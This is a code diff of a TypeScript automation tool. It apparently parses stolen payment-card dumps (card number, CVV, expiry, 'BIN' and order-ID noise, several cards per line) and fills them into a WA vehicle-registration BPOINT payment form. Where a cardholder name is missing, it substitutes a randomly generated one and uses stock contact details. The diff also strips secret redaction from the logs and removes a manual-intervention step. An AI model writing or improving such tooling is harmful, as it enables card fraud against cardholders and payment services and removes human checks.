@@ -79,6 +79,38 @@ export function redactSecretsInText(msg: string): string {
   return s;
 }
 
+export const RANDOM_FIRST_NAMES = [
+  'James', 'Oliver', 'William', 'Jack', 'Noah', 'Thomas', 'Lucas', 'Liam', 'Alexander', 'Ethan',
+  'Henry', 'Max', 'Charlie', 'Samuel', 'Benjamin', 'Daniel', 'Matthew', 'Harry', 'Mason', 'Leo',
+  'Charlotte', 'Olivia', 'Amelia', 'Isla', 'Mia', 'Ava', 'Grace', 'Chloe', 'Willow', 'Sophie',
+  'Emily', 'Ella', 'Harper', 'Zoe', 'Ruby', 'Evie', 'Sarah', 'Emma', 'Jessica', 'Georgia',
+  'David', 'John', 'Michael', 'Robert', 'Daniel', 'Christopher', 'Ryan', 'Nathan', 'Caleb', 'Isaac'
+];
+
+export const RANDOM_LAST_NAMES = [
+  'Smith', 'Jones', 'Williams', 'Brown', 'Wilson', 'Taylor', 'Johnson', 'White', 'Martin', 'Anderson',
+  'Thompson', 'Nguyen', 'Thomas', 'Walker', 'Harris', 'Lee', 'Ryan', 'Robinson', 'Kelly', 'King',
+  'Davis', 'Wright', 'Evans', 'Clark', 'Roberts', 'Hall', 'Campbell', 'Edwards', 'Turner', 'Phillips',
+  'Miller', 'Watson', 'Cooper', 'Peterson', 'Collins', 'Hughes', 'Bennett', 'Carter', 'Stewart', 'Morgan'
+];
+
+export function generateRandomName(): string {
+  const first = RANDOM_FIRST_NAMES[Math.floor(Math.random() * RANDOM_FIRST_NAMES.length)];
+  const last = RANDOM_LAST_NAMES[Math.floor(Math.random() * RANDOM_LAST_NAMES.length)];
+  return `${first} ${last}`;
+}
+
+export function formatCardToPipe(card: ExtractedCard | { cardholder_name?: string; card_number?: string; expiry_month?: string; expiry_year?: string; cvv?: string }): string {
+  const name = card.cardholder_name && card.cardholder_name !== 'Valued Customer' && card.cardholder_name !== 'Unknown'
+    ? capCardholderName(card.cardholder_name)
+    : generateRandomName();
+  const pan = String(card.card_number || '').replace(/[\s-]/g, '');
+  const mm = String(card.expiry_month || '12').padStart(2, '0');
+  const yy = String(card.expiry_year || '27').slice(-2);
+  const cvv = String(card.cvv || '');
+  return `${name}|${pan}|${mm}|${yy}|${cvv}`;
+}
+
 export interface ExtractedCard {
   cardholder_name: string;
   card_number: string;
@@ -87,95 +119,369 @@ export interface ExtractedCard {
   cvv: string;
 }
 
+/** Restrict a cardholder name to a maximum of two words (First Last). */
+export function capCardholderName(name: string | null | undefined): string {
+  const words = String(name ?? '').trim().split(/\s+/).filter(Boolean);
+  return words.slice(0, 2).join(' ');
+}
+
+/** Luhn checksum validation for a digits-only PAN. */
+export function luhnValid(pan: string): boolean {
+  const digits = String(pan ?? '').replace(/\D/g, '');
+  if (digits.length < 13 || digits.length > 19) return false;
+  let sum = 0;
+  let dbl = false;
+  for (let i = digits.length - 1; i >= 0; i--) {
+    let d = digits.charCodeAt(i) - 48;
+    if (dbl) {
+      d *= 2;
+      if (d > 9) d -= 9;
+    }
+    sum += d;
+    dbl = !dbl;
+  }
+  return sum % 10 === 0;
+}
+
+/** Plausible issuer prefix (Visa 4, Mastercard 51-55 / 2-series, Amex 34/37, Discover/UnionPay 6). */
+function plausibleIin(pan: string): boolean {
+  if (!/^\d{13,19}$/.test(pan)) return false;
+  const n = pan.charCodeAt(0) - 48;
+  const n2 = pan.charCodeAt(1) - 48;
+  if (n === 4) return true;
+  if (n === 2) return true;
+  if (n === 5 && n2 >= 1 && n2 <= 5) return true;
+  if (n === 3 && (n2 === 4 || n2 === 7)) return true;
+  if (n === 6) return true;
+  return false;
+}
+
+/**
+ * A digit run longer than 19 digits means foreign digits are glued to the PAN
+ * (e.g. "External Order ID: 12140682" + "4363952101206451" → "121406824363952101206451").
+ * The PAN is the run suffix that scores best on issuer prefix, Luhn and common length.
+ */
+function bestGluedSuffix(run: string): string | null {
+  let best: string | null = null;
+  let bestScore = 0;
+  for (let len = 13; len <= 19 && len <= run.length; len++) {
+    const cand = run.slice(run.length - len);
+    let score = 0;
+    if (plausibleIin(cand)) score += 25;
+    if (luhnValid(cand)) score += 20;
+    if (len === 16) score += 30;
+    else if (len === 15 && (cand.startsWith('34') || cand.startsWith('37'))) score += 20;
+    else if (len === 19) score += 10;
+    if (score > bestScore) {
+      bestScore = score;
+      best = cand;
+    }
+  }
+  if (best && (plausibleIin(best) || luhnValid(best))) return best;
+  return null;
+}
+
+interface PanCandidate {
+  pan: string;
+  start: number;
+  end: number;
+}
+
+/**
+ * Locate every card number candidate in a line:
+ *  - cleanly delimited PANs (13-19 digits, optionally spaced/hyphenated), and
+ *  - PANs glued inside longer digit runs (order IDs etc.) via suffix scoring.
+ */
+function findPanCandidates(raw: string): PanCandidate[] {
+  const out: PanCandidate[] = [];
+  const formatted = /(?:^|[^\d])(\d{4}[ -]?\d{4}[ -]?\d{4}[ -]?\d{1,7}|\d{13,19})(?:[^\d]|$)/g;
+  let m: RegExpExecArray | null;
+  while ((m = formatted.exec(raw)) !== null) {
+    const prefixLen = m[0].startsWith(m[1]) ? 0 : 1;
+    const start = m.index + prefixLen;
+    const pan = m[1].replace(/[\s-]/g, '');
+    // A clean delimiter alone is not proof of a card: phone numbers,
+    // reference IDs and dates are also 13-19 digit runs. Require a
+    // plausible issuer prefix or a Luhn pass so dump lines with a
+    // phone/IP don't mint phantom cards in the queue.
+    if (!plausibleIin(pan) && !luhnValid(pan)) continue;
+    out.push({ pan, start, end: start + m[1].length });
+  }
+  const runs = /\d+/g;
+  let r: RegExpExecArray | null;
+  while ((r = runs.exec(raw)) !== null) {
+    const digits = r[0];
+    if (digits.length < 20) continue; // 13-19 digit runs are already matched above
+    const suffix = bestGluedSuffix(digits);
+    if (suffix) {
+      out.push({ pan: suffix, start: r.index + digits.length - suffix.length, end: r.index + digits.length });
+    }
+  }
+  out.sort((a, b) => a.start - b.start);
+  return out;
+}
+
+interface ExtractedFields {
+  expiryMonth: string;
+  expiryYear: string;
+  cvv: string;
+  cardholderName: string;
+}
+
+/** Noise words that must never become part of a cardholder name. */
+const NAME_NOISE_WORD_RE = /^(cvv|cvc|csc|cvn|ccnum|exp|expiry|expires|date|card|num|number|pan|visa|mastercard|amex|order|bin|bank|brand|country|address|zip|postal|phone|email|check|results|unknown|city|state|dob|live|external|code|holder|name)$/i;
+
+/** Score how much a cleaned text segment looks like a person's name (0 = not a name). */
+function personNameScore(segment: string): number {
+  const words = segment.split(/\s+/).filter(Boolean);
+  if (words.length === 0 || words.length > 4) return 0;
+  let score = 0;
+  for (const w of words) {
+    if (!/^[A-Za-z'’.\-]+$/.test(w)) return 0; // digits / @ / emoji etc.
+    if (NAME_NOISE_WORD_RE.test(w)) return 0;
+    if (/^[A-Z][a-z'’.\-]+$/.test(w)) score += 3; // Titlecase
+    else if (/^[A-Z]{2,}$/.test(w)) score -= 1; // ALLCAPS
+    else score += 1; // lowercase
+  }
+  return score;
+}
+
+/**
+ * Trim a labeled-name value: cut label words glued onto the surname
+ * ("Scott GuthriePHONE" → "Scott Guthrie") and drop noise label words.
+ */
+function cleanLabeledName(value: string): string {
+  const out: string[] = [];
+  for (const w of value.split(/\s+/).filter(Boolean)) {
+    if (NAME_NOISE_WORD_RE.test(w)) continue; // PHONE, EMAIL, CITY …
+    const m = w.match(/^(.+?[a-z])([A-Z]{3,})$/); // "GuthriePHONE" → "Guthrie" + "PHONE"
+    out.push(m ? m[1] : w);
+  }
+  // Names are restricted to a maximum of two words.
+  return capCardholderName(out.join(' ').trim());
+}
+
+/**
+ * Extract expiry / CVV / cardholder name from the text surrounding an
+ * already-located PAN. The PAN itself must already be spliced out of `context`.
+ */
+function extractFields(context: string): ExtractedFields {
+  let remaining = context;
+
+  // 2. Extract Expiry — labeled first (EXP DATE: 09/27, EXP: 09|27, EXP: 0927, VALID THRU 09/27), then generic
+  let expiryMonth = '';
+  let expiryYear = '';
+
+  const labeledExpiry = remaining.match(/(?:exp(?:iry)?\s*date|exp(?:iry|ires)?|valid\s*(?:thru|until))\s*[:=\-]?\s*(\d{1,2})\s*[\/\-|]\s*(\d{2,4})(?!\d)/i)
+    || remaining.match(/(?:exp(?:iry)?\s*date|exp(?:iry|ires)?|valid\s*(?:thru|until))\s*[:=\-]?\s*(\d{2})(\d{2})\b/i);
+  if (labeledExpiry) {
+    const lm = parseInt(labeledExpiry[1], 10);
+    if (lm >= 1 && lm <= 12) {
+      expiryMonth = String(lm).padStart(2, '0');
+      expiryYear = labeledExpiry[2].slice(-2);
+      remaining = remaining.replace(labeledExpiry[0], ' ');
+    }
+  }
+  if (!expiryMonth) {
+    // Match slash/dash/pipe format: MM/YY, MM/YYYY, MM-YY, MM-YYYY, MM|YY
+    const slashExpiry = remaining.match(/(?:^|[^\d])(0[1-9]|1[0-2])[\/\-\|](20\d{2}|\d{2})(?:[^\d]|$)/);
+    if (slashExpiry) {
+      expiryMonth = slashExpiry[1].padStart(2, '0');
+      expiryYear = slashExpiry[2].slice(-2);
+      remaining = remaining.replace(slashExpiry[0], ' ');
+    } else {
+      // Look for 4-digit or 2-digit year (e.g. 2024..2049 or 24..49)
+      const yearMatch = remaining.match(/(?:^|[^\d])(20[2-4]\d|[2-4]\d)(?:[^\d]|$)/);
+      if (yearMatch) {
+        expiryYear = yearMatch[1].slice(-2);
+        remaining = remaining.replace(yearMatch[0], ' ');
+      }
+
+      // Look for month 01-12 or 1-12
+      const monthMatch = remaining.match(/(?:^|[^\d])(0[1-9]|1[0-2]|[1-9])(?:[^\d]|$)/);
+      if (monthMatch) {
+        expiryMonth = monthMatch[1].padStart(2, '0');
+        remaining = remaining.replace(monthMatch[0], ' ');
+      }
+    }
+  }
+
+  // 3. Extract CVV — labeled first (CVV: 508 / CSC=429), then positional (3 or 4 digits)
+  let cvv = '';
+  const labeledCvv = remaining.match(/\b(?:cvv|cvc|csc|cvn|security\s*code|verification\s*code)\s*[:=\-]?\s*(\d{3,4})\b/i);
+  if (labeledCvv) {
+    cvv = labeledCvv[1];
+    remaining = remaining.replace(labeledCvv[0], ' ');
+  } else {
+    const cvvMatch = remaining.match(/(?:^|[^\d])(\d{3,4})(?:[^\d]|$)/);
+    if (cvvMatch) {
+      cvv = cvvMatch[1];
+      remaining = remaining.replace(cvvMatch[0], ' ');
+    }
+  }
+
+  // 3. Cardholder name — labeled value first (FULL NAME: Scott Guthrie), then the
+  //    best person-like pipe/semicolon segment (|Ojas Khosla|), then short residue.
+  let cardholderName = '';
+
+  const labeledName = remaining.match(/(?:full\s*name|card\s*holder(?:\s*name)?|cardholder(?:\s*name)?|holder|name)\s*[:=]\s*([A-Za-z][A-Za-z'’.\-]*(?:\s+[A-Z][a-z'’.\-]+){0,3})/i);
+  if (labeledName) {
+    cardholderName = cleanLabeledName(labeledName[1]);
+  }
+
+  if (!cardholderName) {
+    let bestName = '';
+    let bestScore = 0;
+    for (const seg of remaining.split(/[|;]+/)) {
+      const segTrim = seg.trim();
+      if (!segTrim) continue;
+      const labelMatch = segTrim.match(/^([a-z][a-z\s]*?)\s*:\s*(.*)$/i);
+      let candidate = segTrim;
+      if (labelMatch) {
+        if (/^(name|cardholder|card\s*holder|holder|full\s*name)$/i.test(labelMatch[1].trim()) && labelMatch[2].trim()) {
+          candidate = labelMatch[2].trim();
+        } else {
+          continue; // labeled noise segment (Order/BIN/Bank/Brand/Zip/...)
+        }
+      }
+      const cleaned = candidate
+        .replace(/[,\/\\()\[\]\t:]/g, ' ')
+        .replace(/\s+/g, ' ')
+        .trim();
+      const score = personNameScore(cleaned);
+      if (score > bestScore) {
+        bestScore = score;
+        bestName = cleaned;
+      }
+    }
+    if (bestScore >= 5) cardholderName = bestName;
+  }
+
+  if (!cardholderName) {
+    // Residue fallback: keep only short (≤4 word) alphabetic leftovers
+    const nameParts: string[] = [];
+    for (const seg of remaining.split(/[|;]+/)) {
+      const segTrim = seg.trim();
+      if (!segTrim) continue;
+      const labelMatch = segTrim.match(/^([a-z][a-z\s]*?)\s*:\s*(.*)$/i);
+      if (labelMatch) {
+        const label = labelMatch[1].trim().toLowerCase();
+        if (/^(name|cardholder|card\s*holder|holder)$/.test(label) && labelMatch[2].trim()) {
+          nameParts.push(labelMatch[2].trim());
+        }
+        continue;
+      }
+      nameParts.push(segTrim);
+    }
+    const cleaned = nameParts
+      .join(' ')
+      .replace(/[,\/\\()\[\]\t:]/g, ' ')
+      .replace(/\s+/g, ' ')
+      .trim();
+
+    if (/[a-zA-Z]{2,}/.test(cleaned)) {
+      const words = cleaned
+        .split(/\s+/)
+        .filter(w => !/^(cvv|cvc|csc|cvn|ccnum|exp|expiry|expires|date|card|num|number|pan|visa|mastercard|amex|order|bin|bank|brand|country|address|zip|postal|phone|email)$/i.test(w) && /[a-zA-Z]/.test(w));
+      if (words.length > 0 && words.length <= 4) {
+        cardholderName = words.join(' ');
+      }
+    }
+  }
+
+  return { expiryMonth, expiryYear, cvv, cardholderName };
+}
+
+function finalizeCard(pan: string, f: ExtractedFields): ExtractedCard {
+  // Cardholder names are restricted to a maximum of two words.
+  let cardholderName = capCardholderName(f.cardholderName);
+  if (!cardholderName || cardholderName === 'Valued Customer' || cardholderName === 'Unknown') {
+    cardholderName = generateRandomName();
+  }
+  return {
+    cardholder_name: cardholderName,
+    card_number: pan,
+    expiry_month: f.expiryMonth || '12',
+    expiry_year: f.expiryYear || '27',
+    cvv: f.cvv || '',
+  };
+}
+
+/**
+ * Extract every card on a single line. A line can hold multiple cards
+ * (e.g. "CCNUM: 4639…CVV: 784EXP DATE: 05/28…CCNUM: 4639…CVV: 849…"), so each
+ * PAN reads its expiry/CVV/name from the text after it, up to the next PAN.
+ */
+function extractCardsFromLine(raw: string): ExtractedCard[] {
+  const candidates = findPanCandidates(raw);
+  const cards: ExtractedCard[] = [];
+  for (let k = 0; k < candidates.length; k++) {
+    const { pan, start, end } = candidates[k];
+    let fields: ExtractedFields;
+    if (candidates.length === 1) {
+      // Prefer the text after the PAN (dump lines put dates, phones
+      // and order numbers before it, which pollute the CVV/expiry
+      // picks), then fall back to the whole line with the PAN
+      // spliced out for anything still missing.
+      const after = raw.slice(end);
+      fields = extractFields(after);
+      if (!fields.expiryMonth || !fields.cvv || !fields.cardholderName) {
+        const whole = extractFields(raw.slice(0, start) + ' ' + raw.slice(end));
+        fields = {
+          expiryMonth: fields.expiryMonth || whole.expiryMonth,
+          expiryYear: fields.expiryYear || whole.expiryYear,
+          cvv: fields.cvv || whole.cvv,
+          cardholderName: fields.cardholderName || whole.cardholderName,
+        };
+      }
+    } else {
+      const after = raw.slice(end, k + 1 < candidates.length ? candidates[k + 1].start : raw.length);
+      fields = extractFields(after);
+      if (!fields.expiryMonth && !fields.cvv) {
+        // Nothing after the PAN — try the text between the previous PAN and this one
+        const before = raw.slice(k > 0 ? candidates[k - 1].end : 0, start);
+        const fb = extractFields(before);
+        fields = {
+          expiryMonth: fields.expiryMonth || fb.expiryMonth,
+          expiryYear: fields.expiryYear || fb.expiryYear,
+          cvv: fields.cvv || fb.cvv,
+          cardholderName: fields.cardholderName || fb.cardholderName,
+        };
+      }
+    }
+    cards.push(finalizeCard(pan, fields));
+  }
+  return cards;
+}
+
 /**
  * Robust extractor that automatically parses payment card credentials
- * from arbitrary line formats (pipe, comma, space, colon, slash, tab, etc.).
+ * from arbitrary line formats (pipe, comma, space, colon, slash, tab,
+ * labeled dumps, digit runs glued to order IDs, multiple cards per line, etc.).
+ * Automatically assigns a random First + Last name if name is omitted.
  */
 export function extractCardFromLine(line: string | null | undefined): ExtractedCard | null {
   if (!line || typeof line !== 'string') return null;
   const raw = line.trim();
   if (!raw || raw.startsWith('#')) return null;
-
-  // 1. Extract the PAN (13 to 19 digits, optionally spaced or hyphenated)
-  const panMatch = raw.match(/(?:^|[^\d])(\d{4}[ -]?\d{4}[ -]?\d{4}[ -]?\d{1,7}|\d{13,19})(?:[^\d]|$)/);
-  if (!panMatch) return null;
-
-  const cardNumber = panMatch[1].replace(/[\s-]/g, '');
-  if (cardNumber.length < 13 || cardNumber.length > 19) return null;
-
-  let remaining = raw.replace(panMatch[1], ' ');
-
-  // 2. Extract Expiry Date
-  let expiryMonth = '';
-  let expiryYear = '';
-
-  // Match slash or dash format: MM/YY, MM/YYYY, MM-YY, MM-YYYY
-  const slashExpiry = remaining.match(/(?:^|[^\d])(0[1-9]|1[0-2])[\/\-](20\d{2}|\d{2})(?:[^\d]|$)/);
-  if (slashExpiry) {
-    expiryMonth = slashExpiry[1].padStart(2, '0');
-    expiryYear = slashExpiry[2].slice(-2);
-    remaining = remaining.replace(slashExpiry[0], ' ');
-  } else {
-    // Look for 4-digit or 2-digit year (e.g. 2024..2039 or 24..39)
-    const yearMatch = remaining.match(/(?:^|[^\d])(20[2-3]\d|[2-3]\d)(?:[^\d]|$)/);
-    if (yearMatch) {
-      expiryYear = yearMatch[1].slice(-2);
-      remaining = remaining.replace(yearMatch[0], ' ');
-    }
-
-    // Look for month 01-12 or 1-12
-    const monthMatch = remaining.match(/(?:^|[^\d])(0[1-9]|1[0-2]|[1-9])(?:[^\d]|$)/);
-    if (monthMatch) {
-      expiryMonth = monthMatch[1].padStart(2, '0');
-      remaining = remaining.replace(monthMatch[0], ' ');
-    }
-  }
-
-  // 3. Extract CVV (3 or 4 digits)
-  let cvv = '';
-  const cvvMatch = remaining.match(/(?:^|[^\d])(\d{3,4})(?:[^\d]|$)/);
-  if (cvvMatch) {
-    cvv = cvvMatch[1];
-    remaining = remaining.replace(cvvMatch[0], ' ');
-  }
-
-  // 4. Extract Cardholder Name from leftover words
-  let cardholderName = '';
-  const cleaned = remaining
-    .replace(/[|;:,\/\\()\[\]]/g, ' ')
-    .replace(/\s+/g, ' ')
-    .trim();
-
-  if (/[a-zA-Z]{2,}/.test(cleaned)) {
-    const words = cleaned
-      .split(/\s+/)
-      .filter(w => !/^(cvv|cvc|csc|exp|expiry|date|card|visa|mastercard|amex)$/i.test(w) && /[a-zA-Z]/.test(w));
-    if (words.length > 0) {
-      cardholderName = words.join(' ');
-    }
-  }
-
-  if (!cardholderName) {
-    cardholderName = 'Valued Customer';
-  }
-
-  return {
-    cardholder_name: cardholderName,
-    card_number: cardNumber,
-    expiry_month: expiryMonth || '12',
-    expiry_year: expiryYear || '27',
-    cvv: cvv || '',
-  };
+  const cards = extractCardsFromLine(raw);
+  return cards.length > 0 ? cards[0] : null;
 }
 
-/** Extract multiple cards from multiline text */
+/** Extract multiple cards from multiline text (deduped by number|mm|yy|cvv) */
 export function extractCardsFromText(text: string | null | undefined): ExtractedCard[] {
   if (!text || typeof text !== 'string') return [];
-  const lines = text.split('\n');
   const cards: ExtractedCard[] = [];
-  for (const line of lines) {
-    const card = extractCardFromLine(line);
-    if (card) cards.push(card);
+  const seen = new Set<string>();
+  for (const line of text.split('\n')) {
+    const raw = line.trim();
+    if (!raw || raw.startsWith('#')) continue;
+    for (const card of extractCardsFromLine(raw)) {
+      const key = `${card.card_number}|${card.expiry_month}|${card.expiry_year}|${card.cvv}`;
+      if (seen.has(key)) continue;
+      seen.add(key);
+      cards.push(card);
+    }
   }
   return cards;
 }
@@ -331,15 +637,8 @@ export function logger(msg: string, level: LogLevel = 'info', options: LogOption
     ? `[${timeStr}] ${indentStr}${symbol} ${msg}`
     : `${indentStr}${symbol} ${msg}`;
   
-  // Add color to console output only
-  const consoleMsg = level === 'info' 
-    ? formatted 
-    : `${colorCode}${formatted}${resetCode}`;
-  
-  const safeConsole = redactSecretsInText(consoleMsg);
-  const safeFile = redactSecretsInText(formatted);
-  console.log(safeConsole);
-  fs.appendFileSync(logFile, safeFile + '\n'); // File gets plain text (secrets redacted)
+  console.log(level === 'info' ? formatted : `${colorCode}${formatted}${resetCode}`);
+  fs.appendFileSync(logFile, formatted + '\n'); // Full unredacted output
   rotateLogIfHuge(logFile);
 }
 
@@ -350,6 +649,66 @@ export async function waitForPageReady(page: PageLike, timeout = 10000) {
     await page.waitForLoadState('domcontentloaded', { timeout: t });
     await page.waitForTimeout(pace(800, 0.25, 80)); // Give JS time to render
   } catch {}
+}
+
+/**
+ * Outcome of a WA account-lookup plate search.
+ *  - 'results'    : the lookup rendered vehicle/account details (Proceed is available)
+ *  - 'no_payment' : explicit "no payments currently required for vehicle X" feedback
+ *  - 'form'       : still/again the bare search form (the submit did not take effect)
+ */
+export type SearchOutcome = 'results' | 'no_payment' | 'form';
+
+/**
+ * Classify the account-lookup body text after a plate search submit.
+ *
+ * The bare form's "Press Search to submit your request" hint is DEFAULT text on the
+ * empty form, so it must never be read as "no payment due" — it is present exactly
+ * when the search silently failed (page re-rendered as the bare form).
+ */
+export function classifySearchPage(bodyText: string, plate: string): SearchOutcome {
+  const text = String(bodyText || '').toLowerCase();
+  const plateLower = String(plate || '').toLowerCase();
+
+  if (text.includes('no payments currently required') || text.includes('no payment required for vehicle')) {
+    return 'no_payment';
+  }
+  if (text.includes('payment due before') || text.includes('account type') || text.includes('amount due')) {
+    return 'results';
+  }
+  // Plate echoed somewhere other than the (still present) search form = results rendered.
+  if (plateLower && text.includes(plateLower) && !text.includes('press search to submit')) {
+    return 'results';
+  }
+  return 'form';
+}
+
+/**
+ * Wait for the plate search to actually produce a result.
+ *
+ * Returns as soon as the page leaves the bare-search-form state, or 'form' if the
+ * submit never took effect within `timeout` ms (caller should retry the search).
+ */
+export async function waitForSearchOutcome(
+  page: PageLike,
+  plate: string,
+  timeout = 12000
+): Promise<SearchOutcome> {
+  const maxWait = isFastMode() ? Math.min(timeout, 10000) : timeout;
+  const startTime = Date.now();
+  let outcome: SearchOutcome = 'form';
+
+  while (Date.now() - startTime < maxWait) {
+    let bodyText = '';
+    try {
+      bodyText = (await page.innerText('body')) || '';
+    } catch {}
+    outcome = classifySearchPage(bodyText, plate);
+    if (outcome !== 'form') return outcome;
+    await page.waitForTimeout(pace(400, 0.2, 100));
+  }
+
+  return outcome;
 }
 
 /** Check if page is still usable */
@@ -584,7 +943,7 @@ export async function fillCardDetails(page: PageLike, card: any): Promise<{
 }> {
   const { card_number, cvv } = card;
   const { mm, yy } = getExpiryMonthYear(card);
-  const cardholderName =
+  let cardholderName =
     card.cardholder_name ||
     card.holderName ||
     card.cardholderName ||
@@ -594,14 +953,25 @@ export async function fillCardDetails(page: PageLike, card: any): Promise<{
     card.name ||
     card.fullName ||
     card.full_name ||
-    'Valued Customer';
+    '';
+  if (!cardholderName || cardholderName === 'Valued Customer' || cardholderName === 'Unknown') {
+    cardholderName = generateRandomName();
+  }
 
-  const tryFillInContext = async (ctx: any, contextName: string, selectors: string[], value: string, label: string): Promise<boolean> => {
+  const tryFillInContext = async (
+    ctx: any,
+    contextName: string,
+    selectors: string[],
+    value: string,
+    label: string,
+    opts: { optional?: boolean; timeout?: number } = {}
+  ): Promise<boolean> => {
     if (!value && value !== '0') return false;
+    const timeout = opts.timeout ?? (isFastMode() ? 250 : 500);
     for (const sel of selectors) {
       try {
         const el = ctx.locator(sel).first();
-        if (await el.isVisible({ timeout: 1500 }).catch(() => false)) {
+        if (await el.isVisible({ timeout }).catch(() => false)) {
           const tag = (await el.evaluate((e: any) => e.tagName.toLowerCase()).catch(() => 'input')) || 'input';
           if (tag === 'select') {
             const possibleVals = [value];
@@ -652,15 +1022,20 @@ export async function fillCardDetails(page: PageLike, card: any): Promise<{
         logger(`Failed to fill ${label} with selector ${sel}: ${e.message}`, 'debug', { indent: 3 });
       }
     }
-    logger(`Could not fill ${label} with any selector`, 'warning', { indent: 3 });
+    if (opts.optional) {
+      logger(`Optional field not present on form: ${label}`, 'debug', { indent: 3 });
+    } else {
+      logger(`Could not fill ${label} with any selector`, 'warning', { indent: 3 });
+    }
     return false;
   };
 
   const tryClickInContext = async (ctx: any, contextName: string, selectors: string[], label: string): Promise<boolean> => {
+    const timeout = isFastMode() ? 250 : 500;
     for (const sel of selectors) {
       try {
         const el = ctx.locator(sel).first();
-        if (await el.isVisible({ timeout: 1000 }).catch(() => false)) {
+        if (await el.isVisible({ timeout }).catch(() => false)) {
           if (typeof el.click === 'function') {
             try {
               await el.click();
@@ -677,10 +1052,11 @@ export async function fillCardDetails(page: PageLike, card: any): Promise<{
   };
 
   const tryCheckInContext = async (ctx: any, contextName: string, selectors: string[], label: string): Promise<boolean> => {
+    const timeout = isFastMode() ? 250 : 500;
     for (const sel of selectors) {
       try {
         const el = ctx.locator(sel).first();
-        if (await el.isVisible({ timeout: 1000 }).catch(() => false)) {
+        if (await el.isVisible({ timeout }).catch(() => false)) {
           let isChecked = false;
           if (typeof el.isChecked === 'function') {
             isChecked = await el.isChecked().catch(() => false);
@@ -713,10 +1089,11 @@ export async function fillCardDetails(page: PageLike, card: any): Promise<{
     'input[type="tel"]', 'input[type="text"]',  // BPOINT often uses generic input types
   ];
 
-  // Wait for card number field (main page or iframe). Fast mode: ~12s, normal: ~60s
+  // Wait for card number field (main page or iframe). Fast mode: ~20 attempts, normal: ~35
+  // WA DoT BPOINT iframe can take 10-15s to render after the Wicket payment redirect.
   let formContext: any = null;
   let contextName = 'main';
-  const formAttempts = isFastMode() ? 12 : 30;
+  const formAttempts = isFastMode() ? 20 : 35;
 
   logger('Waiting for payment form to appear...', 'debug', { indent: 2 });
 
@@ -746,7 +1123,8 @@ export async function fillCardDetails(page: PageLike, card: any): Promise<{
     for (const frame of frames) {
       if (typeof page.mainFrame === 'function' && frame === page.mainFrame()) continue;
       const frameUrl = typeof frame.url === 'function' ? frame.url() : '';
-      const isBpoint = frameUrl.includes('bpoint');
+      // WA DoT uses a CBA BPOINT iframe — URL may contain bpoint, webapi, or CBA paths
+      const isBpoint = frameUrl.includes('bpoint') || frameUrl.includes('/webapi/') || frameUrl.includes('cba.com.au');
 
       // For BPOINT iframe, try all selectors including generic ones
       const selsToTry = isBpoint ? cardFieldSelectors : cardFieldSelectors.slice(0, -2);
@@ -763,10 +1141,11 @@ export async function fillCardDetails(page: PageLike, card: any): Promise<{
       if (formContext) break;
 
       // For BPOINT: also try waiting for any visible input inside the iframe
-      if (isBpoint && attempt > 5) {
+      // Lower threshold from 5→3 attempts so we don't waste time on fast-mode timeouts
+      if (isBpoint && attempt > 3) {
         try {
-          const anyInput = frame.locator('input').first();
-          if (await anyInput.isVisible({ timeout: 500 })) {
+          const anyInput = frame.locator('input[type="text"], input[type="tel"]').first();
+          if (await anyInput.isVisible({ timeout: 600 })) {
             formContext = frame;
             contextName = 'iframe(bpoint-generic)';
             break;
@@ -776,8 +1155,14 @@ export async function fillCardDetails(page: PageLike, card: any): Promise<{
     }
     if (formContext) break;
 
+    // Mid-scan reveal retry: after ~40% of attempts, retry the reveal sequence
+    // in case the iframe loaded late and needs a "NEXT" or "Card" radio click
+    if (attempt === Math.floor(formAttempts * 0.4)) {
+      await revealBpointCardForm(page);
+    }
+
     if (typeof page.waitForTimeout === 'function') {
-      await page.waitForTimeout(pace(2000, 0.35, 200));
+      await page.waitForTimeout(pace(2000, 0.4, 250));
     }
   }
 
@@ -829,7 +1214,7 @@ export async function fillCardDetails(page: PageLike, card: any): Promise<{
   await tryFillInContext(formContext, contextName, [
     'select[name*="cardType" i]', 'select[name*="CardType" i]', '#CardType', '#cardType',
     'select[id*="card" i]', 'select[name*="payment" i]',
-  ], brand, 'Card Type Dropdown');
+  ], brand, 'Card Type Dropdown', { optional: true });
 
   // 2. Fill Cardholder Name
   let filledName = await tryFillInContext(formContext, contextName,
@@ -900,7 +1285,7 @@ export async function fillCardDetails(page: PageLike, card: any): Promise<{
       'input[placeholder*="MM/YY" i]',
       'input[placeholder*="MM / YY" i]',
       'input[placeholder*="MM/YYYY" i]',
-    ], `${mm}/${yy}`, 'Combined Expiry (MM/YY)');
+    ], `${mm}/${yy}`, 'Combined Expiry (MM/YY)', { optional: true });
   }
 
   let filledMonth = false;
@@ -965,24 +1350,32 @@ export async function fillCardDetails(page: PageLike, card: any): Promise<{
     }
   }
 
-  // 6. Fill Contact / Billing Fields if present on the page
+  // 6. Fill Contact / Billing Fields if present on the page (optional: checks form context + outer page)
+  const fillOptionalField = async (selectors: string[], value: string, label: string): Promise<boolean> => {
+    let filled = await tryFillInContext(formContext, contextName, selectors, value, label, { optional: true });
+    if (!filled && formContext !== page && typeof page?.locator === 'function') {
+      filled = await tryFillInContext(page, 'main', selectors, value, label, { optional: true });
+    }
+    return filled;
+  };
+
   const emailVal = card.email || 'accounts@paymentops.com.au';
-  await tryFillInContext(formContext, contextName, [
+  await fillOptionalField([
     '#EmailAddress', 'input[type="email"]', 'input[name*="email" i]', 'input[id*="email" i]', 'input[placeholder*="email" i]',
   ], emailVal, 'Email Address');
 
   const phoneVal = card.phone || card.mobile || '0412345678';
-  await tryFillInContext(formContext, contextName, [
+  await fillOptionalField([
     '#MobileNumber', '#PhoneNumber', 'input[type="tel"]', 'input[name*="phone" i]', 'input[name*="mobile" i]',
   ], phoneVal, 'Phone Number');
 
   const zipVal = card.zip || card.postcode || card.zip_code || '6000';
-  await tryFillInContext(formContext, contextName, [
+  await fillOptionalField([
     '#Postcode', '#ZipCode', 'input[name*="postcode" i]', 'input[name*="zip" i]', 'input[id*="postcode" i]', 'input[autocomplete="postal-code"]',
   ], zipVal, 'Postcode');
 
   if (card.address) {
-    await tryFillInContext(formContext, contextName, [
+    await fillOptionalField([
       'input[name*="address" i]', 'input[id*="address" i]', 'input[autocomplete="street-address"]',
     ], card.address, 'Address');
   }
@@ -1080,30 +1473,9 @@ export async function waitForCardSelection(plate: string): Promise<any> {
     return nextCard;
   }
 
-  // Fall back to manual intervention
-  logger('Waiting for card selection (manual intervention required)...', 'info', { indent: 2 });
-
-  return new Promise((resolve) => {
-    let checkCount = 0;
-    const checkInterval = setInterval(() => {
-      checkCount++;
-      if (checkCount % 15 === 0) { // Log every 30 seconds
